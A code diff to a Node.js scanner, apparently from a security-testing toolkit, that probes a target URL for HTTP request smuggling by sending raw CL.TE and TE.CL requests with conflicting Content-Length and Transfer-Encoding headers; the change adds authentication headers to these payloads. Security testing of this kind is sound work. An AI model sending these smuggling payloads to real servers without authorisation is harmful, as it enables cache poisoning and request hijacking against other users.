@@ -1,5 +1,5 @@
 #!/usr/bin/env node
-import { installWebAuth } from "./_web_auth.mjs";
+import { installWebAuth, rawAuthHeaderLines } from "./_web_auth.mjs";
 installWebAuth();
 // web_smuggle_scan.mjs — HTTP 请求走私探测（CL.TE / TE.CL 歧义请求差异对比）
 // 用法: node tools/attacks/web_smuggle_scan.mjs <http(s)://target/path> [--json]
@@ -30,15 +30,16 @@ function rawSend(payload, timeoutMs = 4000) {
     socket.on("error", () => { clearTimeout(timer); finish(); });
   });
 }
-const baselineReq = `GET ${path} HTTP/1.1\r\nHost: ${u.host}\r\nConnection: close\r\n\r\n`;
+const authLines = rawAuthHeaderLines();
+const baselineReq = `GET ${path} HTTP/1.1\r\nHost: ${u.host}\r\n${authLines}Connection: close\r\n\r\n`;
 const baseline = await rawSend(baselineReq);
 const baselineStatus = (baseline.match(/HTTP\/1\.[01] (\d{3})/) || [])[1] || "none";
 
 // CL.TE: front-end uses Transfer-Encoding, backend uses Content-Length
-const clte = `POST ${path} HTTP/1.1\r\nHost: ${u.host}\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n0\r\n\r\nG`;
+const clte = `POST ${path} HTTP/1.1\r\nHost: ${u.host}\r\n${authLines}Content-Length: 6\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n0\r\n\r\nG`;
 const clteRes = await rawSend(clte);
 // TE.CL
-const tecl = `POST ${path} HTTP/1.1\r\nHost: ${u.host}\r\nContent-Length: 3\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n8\r\nSMUGGLED\r\n0\r\n\r\n`;
+const tecl = `POST ${path} HTTP/1.1\r\nHost: ${u.host}\r\n${authLines}Content-Length: 3\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n8\r\nSMUGGLED\r\n0\r\n\r\n`;
 const teclRes = await rawSend(tecl);
 
 function analyze(name, text) {
